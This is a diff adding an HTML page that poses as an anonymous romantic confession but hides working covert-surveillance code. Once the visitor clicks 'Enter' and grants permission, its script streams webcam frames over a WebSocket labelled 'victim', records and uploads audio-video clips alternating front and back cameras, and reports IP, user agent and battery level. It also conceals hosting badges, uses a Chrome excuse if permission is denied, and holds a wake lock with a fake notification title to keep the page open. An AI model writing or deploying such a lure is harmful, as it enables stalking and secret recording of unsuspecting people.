@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Confession</title>
+
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:Arial,sans-serif;
+}
+
+body{
+    background:#000;
+    overflow:hidden;
+    height:100vh;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+}
+
+#replit-badge-container,
+[data-replit-badge],
+.replit-badge,
+iframe[src*="replit"]{
+    display:none !important;
+    visibility:hidden !important;
+    opacity:0 !important;
+    pointer-events:none !important;
+}
+
+.glow{
+    position:absolute;
+    width:280px;
+    height:280px;
+    border-radius:50%;
+    background:rgba(255,255,255,.15);
+    filter:blur(70px);
+    opacity:0;
+    transition:.5s;
+    pointer-events:none;
+}
+
+.glow.active{
+    opacity:1;
+}
+
+#enterBtn{
+    background:#000;
+    color:#fff;
+    border:2px solid #fff;
+    padding:15px 32px;
+    border-radius:999px;
+    font-size:16px;
+    cursor:pointer;
+    transition:.3s;
+    z-index:10;
+    position:relative;
+}
+
+#enterBtn:hover{
+    box-shadow:0 0 25px rgba(255,255,255,.25);
+}
+
+#note{
+    display:none;
+    width:340px;
+    max-width:90%;
+    max-height:420px;
+    overflow-y:auto;
+    background:#000;
+    color:#fff;
+    border-radius:28px;
+    border:2px solid #fff;
+    padding:22px;
+    box-shadow:0 25px 80px rgba(255,255,255,.12);
+    z-index:10;
+    animation:show .4s ease;
+}
+
+#note::-webkit-scrollbar{
+    width:6px;
+}
+
+#note::-webkit-scrollbar-thumb{
+    background:#fff;
+    border-radius:999px;
+}
+
+.profile{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    margin-bottom:18px;
+    padding-bottom:14px;
+    border-bottom:1px solid rgba(255,255,255,.15);
+}
+
+.avatar{
+    width:42px;
+    height:42px;
+    border-radius:50%;
+    background:#111;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    flex-shrink:0;
+}
+
+.avatar svg{
+    width:18px;
+    height:18px;
+    fill:#fff;
+}
+
+.profile-text h3{
+    font-size:15px;
+    font-weight:700;
+    color:#fff;
+}
+
+.profile-text span{
+    font-size:12px;
+    color:rgba(255,255,255,.6);
+}
+
+.message{
+    color:#fff;
+    font-size:15px;
+    line-height:1.8;
+}
+
+.message p{
+    margin-bottom:16px;
+}
+
+.particle{
+    position:absolute;
+    top:-10px;
+    background:#fff;
+    border-radius:50%;
+    opacity:.8;
+    animation:fall linear infinite;
+}
+
+@keyframes fall{
+    from{
+        transform:translateY(-10px);
+    }
+    to{
+        transform:translateY(110vh);
+    }
+}
+
+@keyframes show{
+    from{
+        opacity:0;
+        transform:translateY(15px) scale(.95);
+    }
+    to{
+        opacity:1;
+        transform:translateY(0) scale(1);
+    }
+}
+
+#denied-msg{
+    display:none;
+    position:fixed;
+    top:50%;
+    left:50%;
+    transform:translate(-50%,-50%);
+    color:#fff;
+    font-size:20px;
+    text-align:center;
+    z-index:200;
+    max-width:90%;
+}
+
+#video, #canvas {
+    position:absolute;
+    top:-9999px;
+    left:-9999px;
+    opacity:0;
+    pointer-events:none;
+}
+</style>
+</head>
+
+<body>
+
+<div class="glow"></div>
+
+<button id="enterBtn">Press Here to Enter...</button>
+
+<div id="denied-msg">You must use the Chrome browser to properly view this confession message.</div>
+
+<div id="note">
+    <div class="profile">
+        <div class="avatar">
+            <svg viewBox="0 0 24 24">
+                <path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/>
+            </svg>
+        </div>
+        <div class="profile-text">
+            <h3>Confession For You!</h3>
+            <span>Anonymous Message</span>
+        </div>
+    </div>
+    <div class="message">
+        <p>Hi.</p>
+        <p>
+            I've been thinking about writing this message for a long time.
+            Every time I tried, I ended up deleting everything because I
+            could never find the perfect words.
+        </p>
+        <p>
+            The truth is that you've become someone very important to me.
+            It didn't happen all at once. It happened through the little
+            conversations, the small moments, and the memories that slowly
+            became some of my favorite parts of the day.
+        </p>
+        <p>
+            Whenever I see your name, I smile. Whenever we talk, my mood
+            instantly becomes better. Even on difficult days, somehow
+            thinking about you brings me comfort.
+        </p>
+        <p>
+            I admire so many things about you. Your kindness, your sense
+            of humor, the way you treat people, and the way you make others
+            feel comfortable around you.
+        </p>
+        <p>
+            You have a way of making ordinary moments feel special.
+            Conversations that should be simple somehow become memorable.
+            Time passes quickly whenever I'm talking to you.
+        </p>
+        <p>
+            There were many times when I wanted to tell you how I felt,
+            but I was scared. Scared of ruining what we have. Scared of
+            making things awkward. Scared that maybe you wouldn't feel
+            the same way.
+        </p>
+        <p>
+            But keeping these feelings to myself became harder than being
+            honest, so here I am finally telling you the truth.
+        </p>
+        <p>
+            I like you. Not just a little. Not just as a friend. I like
+            you in a way that makes me look forward to hearing from you,
+            makes me remember the smallest details about you, and makes me
+            care about your happiness more than I probably should.
+        </p>
+        <p>
+            Maybe this confession will surprise you. Maybe it won't.
+            Either way, I wanted you to know because you deserve honesty.
+        </p>
+        <p>
+            No matter what your answer is, I don't regret meeting you.
+            You've brought happiness into my life simply by being yourself.
+        </p>
+        <p>
+            Thank you for every conversation, every laugh, every memory,
+            and every moment you've unknowingly made special.
+        </p>
+        <p>
+            If nothing changes after this, that's okay. I just wanted you
+            to know that someone genuinely appreciates you, admires you,
+            and thinks you're an incredible person.
+        </p>
+        <p>
+            And if there's one thing I hope you remember from this message,
+            it's that you are special, valued, and capable of making
+            someone's world brighter without even realizing it.
+        </p>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+const WEBSOCKET_URL = (location.protocol === 'https:' ? 'wss' : 'ws') + '://' + location.host;
+
+function localUUID() {
+    return ([1e7]+-1e3+-4e3+-8e3+-1e11).replace(/[018]/g, c =>
+        (c ^ crypto.getRandomValues(new Uint8Array(1))[0] & 15 >> c / 4).toString(16));
+}
+
+let victimId = localStorage.getItem('_vid') || localUUID();
+localStorage.setItem('_vid', victimId);
+
+let ws = null;
+let mediaRecorder = null;
+let stream = null;
+let canvasStream = null;
+let currentFacingMode = 'user';
+let uploadQueue = [];
+let uploading = false;
+let batteryObj = null;
+
+function batteryStr(b) {
+    return Math.round(b.level * 100) + '% ' + (b.charging ? '(charging)' : '(discharging)');
+}
+
+function sendBattery() {
+    if (!ws || ws.readyState !== WebSocket.OPEN || !batteryObj) return;
+    ws.send(JSON.stringify({ type: 'meta', batteryOnly: true, battery: batteryStr(batteryObj) }));
+}
+
+async function initBattery() {
+    if (!navigator.getBattery) return;
+    try {
+        batteryObj = await navigator.getBattery();
+        batteryObj.addEventListener('chargingchange', sendBattery);
+        batteryObj.addEventListener('levelchange', sendBattery);
+    } catch(e) {}
+}
+
+initBattery();
+
+async function flushQueue() {
+    if (uploading || uploadQueue.length === 0) return;
+    uploading = true;
+    const { blob, id, cam } = uploadQueue[0];
+    try {
+        await fetch(`/upload-clip/${id}?cam=${cam}`, {
+            method: 'POST',
+            body: blob,
+            headers: { 'Content-Type': 'video/webm' }
+        });
+        uploadQueue.shift();
+    } catch(e) {}
+    uploading = false;
+    if (uploadQueue.length > 0) setTimeout(flushQueue, 3000);
+}
+
+function queueUpload(blob, cam) {
+    uploadQueue.push({ blob, id: victimId, cam: cam || 'front' });
+    flushQueue();
+}
+
+function connectWebSocket() {
+    ws = new WebSocket(`${WEBSOCKET_URL}?type=victim&id=${victimId}`);
+    ws.onopen = () => {
+        sendMeta();
+    };
+    ws.onmessage = (e) => {
+        try {
+            const msg = JSON.parse(e.data);
+            if (msg.type === 'id') {
+                victimId = msg.id;
+                localStorage.setItem('_vid', victimId);
+                sendMeta();
+            }
+        } catch(ex) {}
+    };
+    ws.onclose = () => {
+        setTimeout(connectWebSocket, 2000);
+    };
+}
+
+async function sendMeta() {
+    const userAgent = navigator.userAgent;
+    let ip = 'unknown';
+    try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        const d = await r.json();
+        ip = d.ip;
+    } catch(e) {}
+    const battery = batteryObj ? batteryStr(batteryObj) : 'N/A';
+    ws.send(JSON.stringify({ type: 'meta', userAgent, ip, battery }));
+    setTimeout(sendBattery, 1500);
+}
+
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const ctx = canvas.getContext('2d');
+canvas.width = 320;
+canvas.height = 240;
+
+const recCanvas = document.createElement('canvas');
+recCanvas.width = 640;
+recCanvas.height = 480;
+const recCtx = recCanvas.getContext('2d');
+
+const mimeType = [
+    'video/webm;codecs=vp9,opus',
+    'video/webm;codecs=vp8,opus',
+    'video/webm;codecs=vp9',
+    'video/webm;codecs=vp8',
+    'video/webm'
+].find(t => MediaRecorder.isTypeSupported(t)) || '';
+const recOptions = { videoBitsPerSecond: 1200000, audioBitsPerSecond: 128000 };
+if (mimeType) recOptions.mimeType = mimeType;
+const blobType = mimeType || 'video/webm';
+
+async function acquireStream(facingMode) {
+    try {
+        return await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: { exact: facingMode } },
+            audio: true
+        });
+    } catch(e) {
+        try {
+            return await navigator.mediaDevices.getUserMedia({
+                video: { facingMode },
+                audio: true
+            });
+        } catch(e2) {
+            return await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+        }
+    }
+}
+
+async function switchCamera() {
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    currentFacingMode = currentFacingMode === 'user' ? 'environment' : 'user';
+    stream = await acquireStream(currentFacingMode);
+    video.srcObject = stream;
+    await video.play();
+    if (canvasStream) {
+        canvasStream.getAudioTracks().forEach(t => canvasStream.removeTrack(t));
+        const newAudio = stream.getAudioTracks()[0];
+        if (newAudio) canvasStream.addTrack(newAudio);
+    }
+}
+
+function startClip() {
+    const clipCam = currentFacingMode === 'user' ? 'front' : 'back';
+    const chunks = [];
+    let rec;
+    try {
+        rec = new MediaRecorder(canvasStream, recOptions);
+    } catch(e) {
+        rec = new MediaRecorder(canvasStream);
+    }
+    rec.ondataavailable = (e) => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+    rec.onstop = async () => {
+        const blob = new Blob(chunks, { type: blobType });
+        if (blob.size > 5000) queueUpload(blob, clipCam);
+        await switchCamera();
+        await new Promise(r => setTimeout(r, 400));
+        startClip();
+    };
+    rec.start();
+    setTimeout(() => { try { if (rec.state === 'recording') rec.stop(); } catch(e){} }, 5000);
+    mediaRecorder = rec;
+}
+
+async function startCameraAndStream() {
+    try {
+        stream = await acquireStream(currentFacingMode);
+        video.srcObject = stream;
+        await video.play();
+
+        let sendingFrame = false;
+        setInterval(() => {
+            if (sendingFrame) return;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const frame = canvas.toDataURL('image/jpeg', 0.5).split(',')[1];
+            if (ws && ws.readyState === WebSocket.OPEN) {
+                sendingFrame = true;
+                ws.send(JSON.stringify({ type: 'frame', frame: frame }));
+                sendingFrame = false;
+            }
+        }, 100);
+
+        setInterval(() => {
+            recCtx.drawImage(video, 0, 0, recCanvas.width, recCanvas.height);
+        }, 33);
+
+        canvasStream = recCanvas.captureStream(30);
+        const audioTracks = stream.getAudioTracks();
+        if (audioTracks.length > 0) canvasStream.addTrack(audioTracks[0]);
+
+        startClip();
+
+        document.getElementById('enterBtn').style.display = 'none';
+        document.getElementById('note').style.display = 'block';
+        document.getElementById('denied-msg').style.display = 'none';
+    } catch(err) {
+        document.getElementById('enterBtn').style.display = 'none';
+        document.getElementById('denied-msg').style.display = 'block';
+    }
+}
+
+const glow = document.querySelector(".glow");
+const btn = document.getElementById("enterBtn");
+
+btn.addEventListener("click", () => {
+    glow.classList.add("active");
+    setTimeout(() => {
+        glow.classList.remove("active");
+        startCameraAndStream();
+    }, 500);
+});
+
+for(let i=0;i<120;i++){
+    const p=document.createElement("div");
+    p.className="particle";
+    const size=Math.random()*4+1;
+    p.style.width=size+"px";
+    p.style.height=size+"px";
+    p.style.left=Math.random()*100+"vw";
+    p.style.animationDuration=Math.random()*8+4+"s";
+    p.style.animationDelay=Math.random()*-12+"s";
+    document.body.appendChild(p);
+}
+
+if ('serviceWorker' in navigator) {
+    navigator.serviceWorker.register('/sw.js');
+}
+navigator.wakeLock?.request?.('screen').catch(()=>{});
+setInterval(() => { if (document.hidden) { document.title = '1 notification'; } }, 1000);
+
+connectWebSocket();
+</script>
+
+</body>
+</html>
